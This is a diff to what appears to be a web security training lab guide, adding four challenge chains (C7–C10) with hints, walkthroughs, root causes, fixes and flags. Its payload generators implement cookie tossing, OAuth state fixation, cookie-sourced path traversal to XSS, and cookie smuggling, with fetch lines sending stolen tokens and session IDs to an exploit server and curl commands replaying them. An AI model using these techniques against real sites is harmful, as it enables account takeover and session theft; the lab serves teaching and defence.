@@ -37,6 +37,90 @@ const CLOSED = (stops) => ({
   fix: 'Defense in depth: validate the source, encode every path segment, keep server gadgets closed, and require re-authentication for account changes.',
 });
 
+// ---------------------------------------------------------------- cookie chains (C7–C10)
+const ADMIN_N = 'http://admin.northstar.localhost:57468';
+const STORE_N = 'http://acme.northstar.localhost:57469';
+const PREVIEW_N = 'http://preview.northstar.localhost:57473/mallory-goods/';
+const HOSTS_NOTE = 'Use the northstar.localhost hostnames exactly: cookies belong to a host, so the same app on localhost:<port> is a different cookie jar.';
+const C7_SETUP = `${HOSTS_NOTE} Victim: a separate profile signed in at ${ADMIN_N}/admin as alice / alice. Attacker: you, signed in at ${ADMIN_N} as mallory / mallory (your theme preview is under Themes) and to Partner ID at :57471 as mallory@partnerid / mallory.`;
+const STORE_SETUP = `${HOSTS_NOTE} Victim: a separate profile signed in at ${STORE_N}/account/login as carol@shopper.test / carol, who opens your theme preview link (${PREVIEW_N}). Attacker: you, signed in at ${ADMIN_N} as mallory / mallory (Themes → Theme preview), with the exploit server at :57470.`;
+const PREVIEW_STEP = `Paste the HTML below into Themes → Theme preview as mallory and save it. It is served from ${PREVIEW_N}, a sibling of the admin and storefront, so its script may set cookies for northstar.localhost.`;
+
+export const fullEncode = (s) => [...s].map((c) => (/[A-Za-z0-9]/.test(c) ? c : `%${c.charCodeAt(0).toString(16).toUpperCase().padStart(2, '0')}`)).join('');
+
+export function c7Preview({ state = '<your state>', verifier = '<your verifier>', code = '<your code>', names = ['ns_link_state', 'ns_link_pkce'], path = '/admin' } = {}) {
+  return `<script>
+const D = '; Domain=northstar.localhost; Path=${path}';
+document.cookie = '${names[0]}=${state}' + D;
+document.cookie = '${names[1]}=${verifier}' + D;
+location = '${ADMIN_N}/admin/auth/partnerid/link/callback?code=${code}&state=${state}';
+</script>`;
+}
+
+export const c8Xss = (exploit = EXPLOIT) => `<img src=x onerror="fetch('${exploit}/collect?t='.concat(localStorage['ns.customerToken']))">`;
+export const c8Value = (exploit = EXPLOIT) => `../2019-04/gift_message?text=${encodeURIComponent(c8Xss(exploit))}&x=`;
+export function c8Preview(stage, exploit = EXPLOIT) {
+  const D = '; Domain=northstar.localhost';
+  if (stage === 2) {
+    return `<script>
+document.cookie = 'ns_locale=en${D}; Path=/products';
+document.cookie = 'ns_locale=' + ${JSON.stringify(c8Value(exploit))} + '${D}; Path=/';
+location = '${STORE_N}/products/wool-beanie';
+</script>`;
+  }
+  const value = stage === 1 ? fullEncode(c8Value(exploit)) : c8Value(exploit);
+  return `<script>
+document.cookie = 'ns_locale=' + ${JSON.stringify(value)} + '${D}; Path=/';
+location = '${STORE_N}/';
+</script>`;
+}
+
+export function c9Preview(stage, known = 'mallory-cache-key-1') {
+  const D = '; Domain=northstar.localhost; Path=/api/storefront/account';
+  const cookies = stage === 2
+    ? ['$Version=1', 'q="x', `ns_customer=${known}`, 'z=y"']
+    : [`${stage === 1 ? 'NS_CUSTOMER' : 'ns_customer'}=${known}`];
+  return `<script>
+${cookies.map((c) => `document.cookie = '${c}${D}';`).join('\n')}
+location = '${STORE_N}/account/';
+</script>`;
+}
+
+export function c10Preview(stage, exploit = EXPLOIT) {
+  const sandwich = stage === 0 ? '' : `const D = '; Domain=northstar.localhost';
+document.cookie = '${stage === 2 ? '$version' : '$Version'}=1' + D + '; Path=/api/storefront/consent';
+document.cookie = 'ns_consent="start' + D + '; Path=/api/storefront/consent';
+document.cookie = 'zz=end"' + D + '; Path=/';
+`;
+  return `<script>
+${sandwich}fetch('${STORE_N}/api/storefront/consent', { credentials: 'include' })
+  .then((r) => r.json())
+  .then((d) => fetch('${exploit}/collect?sid=' + /ns_customer=([0-9a-f]+)/.exec(${stage === 0 ? 'd.cookies' : 'd.consent'})[1]));
+</script>`;
+}
+
+const C7_CAPTURE = [
+  `As mallory, on ${ADMIN_N} (the host alice uses), open DevTools → Network → Request blocking and block \`*link/callback*\`. Sign in to Partner ID as mallory@partnerid, then Settings → Connect Partner ID.`,
+  'The blocked callback request holds your `code` and `state`; DevTools → Application → Cookies shows your `ns_link_pkce` verifier. Do not let the callback load, or the code is spent on your own account.',
+];
+const C7_FINISH = [
+  'Alice opens the preview link. Her browser now sends your state and verifier to the link callback, which links mallory@partnerid to the signed-in admin: alice.',
+  `Sign out, open ${ADMIN_N}/admin/login, choose "Continue with Partner ID" as mallory@partnerid, and you land in alice's account. The console confirms it.`,
+];
+const C8_FINISH = [
+  'Carol opens the preview link and lands on the store. The theme builds its banner fetch from your cookie, the gift-message gadget returns your HTML, and innerHTML runs it: her token reaches your exploit log.',
+  `Replay it without a cookie: curl -H "Authorization: Bearer <token>" ${STORE_N}/api/storefront/customer.`,
+];
+const C9_FINISH = [
+  'Carol opens the preview link and lands on her account page, which fetches /api/storefront/account with her cookies. The edge caches her response under the key you chose.',
+  `Within 30 seconds: curl -i -H 'Cookie: ns_customer=mallory-cache-key-1' ${STORE_N}/api/storefront/account (X-Cache: HIT) returns carol's customerToken. If your curl does not resolve *.localhost, add --resolve acme.northstar.localhost:57469:127.0.0.1.`,
+  `Replay the token: curl -H "Authorization: Bearer <token>" ${STORE_N}/api/storefront/customer.`,
+];
+const C10_FINISH = [
+  'Carol opens the preview link; its script reads her HttpOnly session ID from the consent response and sends it to your exploit log as `sid`.',
+  `Use it: curl -X POST -H 'Origin: ${STORE_N}' -H 'Content-Type: application/json' -b 'ns_customer=<sid>' -d '{"email":"mallory@exploit.test"}' ${STORE_N}/api/storefront/account/email.`,
+];
+
 export const GUIDE = {
   c1: {
     title: 'C1 · Orders timeline — CSPT → XSS → ATO',
@@ -554,6 +638,294 @@ export const GUIDE = {
         walkthrough: CLOSED([
           'The config ignores ?announcement=, so there is nothing to poison; the cache key is still query-less, a latent finding.',
           'The theme accepts only known slugs and renders JSON text, and uploads download as attachments.',
+        ]),
+        flag: null,
+      },
+    ],
+  },
+  c7: {
+    title: 'C7 · Partner ID linking — cookie tossing → OAuth state fixation → ATO',
+    realWorld: 'Shopify runs many sibling hosts (admin, storefronts, theme previews, app proxies, checkout), and some of them run merchant- or partner-authored code. Whether a shared parent domain is on the Public Suffix List decides whether those hosts can set cookies for each other. Hunt: hosts running merchant or partner code next to account hosts, and OAuth or account-linking flows that keep `state` or the PKCE verifier only in cookies.',
+    stages: [
+      {
+        objective: 'Get your Partner ID linked to alice\'s admin account, then sign in as her.',
+        release: 'Baseline. Connect Partner ID keeps the OAuth `state` and PKCE verifier in cookies on `/admin`.',
+        setup: C7_SETUP,
+        hints: [
+          'Where does the link callback get the values it compares `state` against? Watch Set-Cookie when you click Connect Partner ID.',
+          'Your theme preview host and the admin share a parent domain. What can a script on preview.northstar.localhost do to admin cookies?',
+          'Start your own link flow, stop it before the callback, and make alice\'s browser carry your state and verifier when it opens your callback URL.',
+        ],
+        walkthrough: {
+          steps: [...C7_CAPTURE, PREVIEW_STEP, ...C7_FINISH],
+          payload: c7Preview(),
+          rootCause: 'The callback trusts cookies as the record of who started the flow, but any sibling host can set those cookies. Cookie-held `state` and PKCE are double-submit values, not a binding to the user.',
+          fix: 'Bind link state and the verifier to the server-side session, and keep user-authored content on a separate registrable domain (or one listed on the Public Suffix List).',
+        },
+        flag: 'NS{c7-s0-tossed-oauth-state}',
+      },
+      {
+        objective: 'Get your Partner ID linked to alice\'s admin account, then sign in as her.',
+        release: 'Link cookies are now HttpOnly and issued at every sign-in, so alice always has her own pair; the callback reads the first match.',
+        setup: C7_SETUP,
+        hints: [
+          'Two cookies with the same name can coexist if their domain or path differ. Which one is sent first?',
+          'Browsers send cookies with the longest matching Path first.',
+          'Set yours with `Path=/admin/auth/partnerid/link`.',
+        ],
+        walkthrough: {
+          steps: [...C7_CAPTURE, PREVIEW_STEP + ' The longer Path puts your cookies ahead of alice\'s in the Cookie header, and the server takes the first match.', ...C7_FINISH],
+          payload: c7Preview({ path: '/admin/auth/partnerid/link' }),
+          rootCause: 'HttpOnly stops scripts reading or overwriting the cookie, not a sibling adding a second cookie with the same name. First-match parsing then lets the attacker choose.',
+          fix: 'Server-side state; reject requests that carry duplicate security cookies.',
+        },
+        flag: 'NS{c7-s1-path-shadowed-state}',
+      },
+      {
+        objective: 'Get your Partner ID linked to alice\'s admin account, then sign in as her.',
+        release: 'A WAF now rejects requests whose Cookie header contains `ns_link_state=` or `ns_link_pkce=` twice. The admin framework parses cookies PHP-style.',
+        setup: C7_SETUP,
+        hints: [
+          'The WAF reads the raw header; the framework reads parsed names. Do they agree on what a name is?',
+          'PHP rewrites `.`, spaces and `[` in cookie names to `_`.',
+          'Name your cookies `ns.link.state` and `ns.link.pkce`, still with the longer Path.',
+        ],
+        walkthrough: {
+          steps: [...C7_CAPTURE, PREVIEW_STEP + ' The WAF sees no duplicate `ns_link_state`, and the framework turns `ns.link.state` into `ns_link_state` and takes it first.', ...C7_FINISH],
+          payload: c7Preview({ names: ['ns.link.state', 'ns.link.pkce'], path: '/admin/auth/partnerid/link' }),
+          rootCause: 'The filter and the application parse cookie names differently, so a name the filter ignores becomes the security cookie inside the app.',
+          fix: 'Enforce rules on the parsed values the app uses (or one shared parser), and stop trusting cookies for flow binding.',
+        },
+        flag: 'NS{c7-s2-php-name-mangling}',
+      },
+      {
+        objective: 'Confirm the chain is closed.',
+        release: 'Link state and PKCE verifier are stored server-side in the session; link cookies are ignored.',
+        setup: C7_SETUP,
+        hints: [
+          'Replay S2: what does the callback compare now?',
+          'Can a cookie from another host change server-side session data?',
+          'What would still matter if the preview host moved to its own domain?',
+        ],
+        walkthrough: CLOSED([
+          'The callback compares `state` against alice\'s own session, which never saw your flow, so it redirects with `link_error=invalid_state`.',
+          'Tossed cookies are ignored entirely. Moving user content to a separate registrable domain would remove the tossing primitive as well.',
+        ]),
+        flag: null,
+      },
+    ],
+  },
+  c8: {
+    title: 'C8 · Storefront locale — cookie-sourced CSPT → XSS → customer ATO',
+    realWorld: 'Shopify themes read storefront cookies set for localization and cart state (for example the `localization` and `cart_currency` cookies), and many themes build section or asset requests from them. Hunt: cookie values that become fetch paths (a CSPT source most scanners ignore), and themes that validate one copy of a cookie but use another.',
+    stages: [
+      {
+        objective: 'Take over carol\'s storefront account; she only opens your theme preview.',
+        release: 'Baseline. The theme loads `/api/storefront/locales/${ns_locale}/banner` into the page with innerHTML.',
+        setup: STORE_SETUP,
+        hints: [
+          'What does the Language switcher store, and how does the theme use it?',
+          'A cookie is a CSPT source too. Which legacy storefront endpoint returns HTML you control?',
+          '`/api/storefront/2019-04/gift_message?text=` echoes the text as HTML. Toss `ns_locale` from the preview host so the banner fetch lands there.',
+        ],
+        walkthrough: {
+          steps: [PREVIEW_STEP + ' It sets `ns_locale` for the whole parent domain; `&x=` swallows the appended `/banner`.', ...C8_FINISH],
+          payload: c8Preview(0),
+          rootCause: 'A cookie value is concatenated into a fetch path whose response is written with innerHTML, and sibling hosts can set that cookie.',
+          fix: 'Allowlist locales, encode path segments, render text, and keep user-authored content off the parent domain.',
+        },
+        flag: 'NS{c8-s0-cookie-cspt}',
+      },
+      {
+        objective: 'Take over carol\'s storefront account; she only opens your theme preview.',
+        release: 'The theme rejects locale cookies containing anything but word characters, `.`, `-` and `%`, then URL-decodes them.',
+        setup: STORE_SETUP,
+        hints: [
+          'Is the value checked before or after decoding?',
+          'Every character can be written as `%XX`.',
+          'Percent-encode the whole S0 value (letters and digits may stay).',
+        ],
+        walkthrough: {
+          steps: [PREVIEW_STEP + ' Every special character is percent-encoded, so the check passes and the theme decodes it back into the traversal.', ...C8_FINISH],
+          payload: c8Preview(1),
+          rootCause: 'Validation runs on the encoded form; the decoded form is used.',
+          fix: 'Decode first, then validate against an allowlist.',
+        },
+        flag: 'NS{c8-s1-validate-before-decode}',
+      },
+      {
+        objective: 'Take over carol\'s storefront account; she only opens your theme preview.',
+        release: 'The theme decodes first and requires a two-letter locale. The check uses `readCookie()`; the banner fetch uses `cookies().ns_locale`.',
+        setup: STORE_SETUP,
+        hints: [
+          'Read both cookie helpers in store.js. What does each return when the same name appears twice?',
+          '`readCookie()` returns the first match; `Object.fromEntries` keeps the last.',
+          'Set `ns_locale=en` with `Path=/products` (sent first on product pages) and your payload with `Path=/`, then send carol to a product page.',
+        ],
+        walkthrough: {
+          steps: [PREVIEW_STEP + ' On /products/* the validated copy is `en`, while the fetched copy is your payload.', ...C8_FINISH],
+          payload: c8Preview(2),
+          rootCause: 'Two parsers disagree on duplicate cookies, so the value that was validated is not the value that is used.',
+          fix: 'One cookie reader; validate and use the same value.',
+        },
+        flag: 'NS{c8-s2-two-cookie-readers}',
+      },
+      {
+        objective: 'Confirm the chain is closed.',
+        release: 'One cookie reader, allowlist `en`/`fr`/`de`, encoded path segment, JSON banner rendered as text, gift message escaped.',
+        setup: STORE_SETUP,
+        hints: [
+          'Replay S2: which value reaches the fetch now?',
+          'Is the gadget still exploitable on its own?',
+          'Which fix still matters if the tossing primitive disappears?',
+        ],
+        walkthrough: CLOSED([
+          'An unknown locale falls back to `en`, the segment is encoded, and the banner is rendered with textContent.',
+          'The gift-message endpoint now escapes its text, so even a fetch to it renders inert markup.',
+        ]),
+        flag: null,
+      },
+    ],
+  },
+  c9: {
+    title: 'C9 · Account cache — edge/origin cookie confusion → cached token → customer ATO',
+    realWorld: 'Shopify storefronts and customer accounts sit behind CDN layers that can vary or key responses by cookie. Hunt: edge cache keys built from cookies, and differences between how the edge and the app pick a cookie (first vs last occurrence, name case, quoted values).',
+    stages: [
+      {
+        objective: 'Read carol\'s customer token from the cache, then take over her account.',
+        release: 'Baseline. The edge caches `/api/storefront/account` for 30 s per session, keyed on the `ns_customer` cookie. The origin uses the last `ns_customer` it receives.',
+        setup: STORE_SETUP,
+        hints: [
+          'Compare X-Cache on /api/storefront/account with and without a cookie. What is the cache key?',
+          'nginx\'s `$cookie_ns_customer` is the first occurrence. The origin takes the last.',
+          'Toss `ns_customer=<a value you know>` with `Path=/api/storefront/account` so it is sent first, then send carol to her account page.',
+        ],
+        walkthrough: {
+          steps: [PREVIEW_STEP + ' Your cookie is first in carol\'s header, so the edge keys her response on your value while the origin authenticates her real cookie.', ...C9_FINISH],
+          payload: c9Preview(0),
+          rootCause: 'The cache and the origin identify the user from different cookies, so one user\'s private response is stored under a key another user controls.',
+          fix: 'Never cache authenticated responses at the edge, or key them on exactly what the origin authenticated (and honor `private`).',
+        },
+        flag: 'NS{c9-s0-first-vs-last-cookie}',
+      },
+      {
+        objective: 'Read carol\'s customer token from the cache, then take over her account.',
+        release: 'The origin now takes the first `ns_customer`, like the edge.',
+        setup: STORE_SETUP,
+        hints: [
+          'Do the edge and the origin compare cookie names the same way?',
+          'nginx matches cookie names case-insensitively; the origin does not.',
+          'Toss `NS_CUSTOMER=<your key>` with the long path.',
+        ],
+        walkthrough: {
+          steps: [PREVIEW_STEP + ' nginx treats `NS_CUSTOMER` as the session cookie and keys on it; the origin skips it and authenticates carol.', ...C9_FINISH],
+          payload: c9Preview(1),
+          rootCause: 'Same disagreement, different axis: name case.',
+          fix: 'One canonical cookie parser at every layer, or no cookie-keyed caching of private data.',
+        },
+        flag: 'NS{c9-s1-case-insensitive-edge}',
+      },
+      {
+        objective: 'Read carol\'s customer token from the cache, then take over her account.',
+        release: 'The origin rejects requests carrying more than one session cookie (any case). Its cookie parser is a legacy servlet-style one.',
+        setup: STORE_SETUP,
+        hints: [
+          'How does a legacy parser treat `$Version=1` at the start of the header?',
+          'RFC 2109 quoted values may contain `;`. nginx does not know about quotes.',
+          'Hide your `ns_customer` inside a quoted value: `$Version=1`, `q="x`, `ns_customer=<key>`, `z=y"`, all with the long path and in that order.',
+        ],
+        walkthrough: {
+          steps: [PREVIEW_STEP + ' nginx sees your `ns_customer` first; the origin reads it as part of `q`, sees one session cookie and serves carol.', ...C9_FINISH],
+          payload: c9Preview(2),
+          rootCause: 'Cookie smuggling: quoting rules differ between the edge and the origin, so a cookie exists for one and not the other.',
+          fix: 'Drop legacy quoting, keep one parser, and keep private responses out of shared caches.',
+        },
+        flag: 'NS{c9-s2-quoted-cookie-smuggling}',
+      },
+      {
+        objective: 'Confirm the chain is closed.',
+        release: 'The account API sends `X-Accel-Expires: 0` (never cached) and a strict parser rejects duplicate or malformed session cookies.',
+        setup: STORE_SETUP,
+        hints: [
+          'Replay S2 and check X-Cache.',
+          'Is the cache-key rule still a finding?',
+          'Which fix alone would have stopped all three stages?',
+        ],
+        walkthrough: CLOSED([
+          'The account response is never stored, so there is nothing to read back; X-Cache stays MISS.',
+          'The cookie-keyed cache rule is still a latent finding, harmless only while nothing private is cached.',
+        ]),
+        flag: null,
+      },
+    ],
+  },
+  c10: {
+    title: 'C10 · Consent endpoint — cookie sandwich → HttpOnly session leak → customer ATO',
+    realWorld: 'Consent and analytics endpoints (Shopify has a customer privacy / tracking-consent API) are often callable from every storefront subdomain with credentials. Hunt: endpoints that echo cookie values, CORS that trusts all subdomains, and legacy cookie parsers that honor `$Version` and quoted values.',
+    stages: [
+      {
+        objective: 'Steal carol\'s HttpOnly session cookie and use it to change her account email.',
+        release: 'Baseline. `/api/storefront/consent` returns your consent cookie and, for debugging, the whole Cookie header. CORS allows every `*.northstar.localhost` origin with credentials.',
+        setup: STORE_SETUP,
+        hints: [
+          'Which storefront endpoints can a sibling host read with credentials?',
+          'Look at everything the consent response returns.',
+          'Fetch it from your preview with `credentials: \'include\'` and send `ns_customer` to your exploit log.',
+        ],
+        walkthrough: {
+          steps: [PREVIEW_STEP, ...C10_FINISH],
+          payload: c10Preview(0),
+          rootCause: 'A credentialed CORS endpoint echoes request headers, so HttpOnly cookies become readable from any trusted origin.',
+          fix: 'Never echo cookies; allow CORS only for the exact origins that need it.',
+        },
+        flag: 'NS{c10-s0-cookie-echo}',
+      },
+      {
+        objective: 'Steal carol\'s HttpOnly session cookie and use it to change her account email.',
+        release: 'The debug echo is gone; the endpoint returns only `ns_consent`, read by a legacy cookie parser.',
+        setup: STORE_SETUP,
+        hints: [
+          'Legacy parsers honor `$Version=1` and RFC 2109 quoted values. Can a quoted value span other cookies?',
+          'The browser orders cookies by path length, then by age. Carol\'s session cookie is `Path=/`.',
+          'Put `$Version=1` and `ns_consent="start` on `Path=/api/storefront/consent`, and `zz=end"` on `Path=/` (created after her login).',
+        ],
+        walkthrough: {
+          steps: [PREVIEW_STEP + ' The header becomes `$Version=1; ns_consent="start; ns_customer=…; zz=end"`, so the parser returns carol\'s session inside your consent value.', ...C10_FINISH],
+          payload: c10Preview(1),
+          rootCause: 'Cookie sandwich: legacy quoting lets one cookie value swallow the cookies after it, including HttpOnly ones, and the endpoint reflects it.',
+          fix: 'RFC 6265 parsing only (quotes never span `;`), and do not reflect cookie values.',
+        },
+        flag: 'NS{c10-s1-cookie-sandwich}',
+      },
+      {
+        objective: 'Steal carol\'s HttpOnly session cookie and use it to change her account email.',
+        release: 'A WAF rejects any Cookie header containing `$Version`.',
+        setup: STORE_SETUP,
+        hints: [
+          'Is the WAF match case-sensitive? Is the parser\'s?',
+          'The legacy parser accepts `$version` in any case.',
+          'Use `$version=1`.',
+        ],
+        walkthrough: {
+          steps: [PREVIEW_STEP + ' `$version` passes the case-sensitive WAF and still switches the parser to quoted values.', ...C10_FINISH],
+          payload: c10Preview(2),
+          rootCause: 'A blocklist that does not match the parser\'s own (case-insensitive) rules.',
+          fix: 'Remove the legacy mode instead of filtering for it.',
+        },
+        flag: 'NS{c10-s2-lowercase-version}',
+      },
+      {
+        objective: 'Confirm the chain is closed.',
+        release: 'RFC 6265 parser, no cookie reflection beyond the consent value, and no cross-origin access.',
+        setup: STORE_SETUP,
+        hints: [
+          'Replay S2: does the preview still read the response?',
+          'What does the consent value contain now?',
+          'Which fix still matters if CORS were reopened?',
+        ],
+        walkthrough: CLOSED([
+          'Without CORS headers the preview cannot read the response at all.',
+          'Even same-origin, the RFC 6265 parser returns only `"start` for `ns_consent`, so nothing sensitive is reflected.',
         ]),
         flag: null,
       },
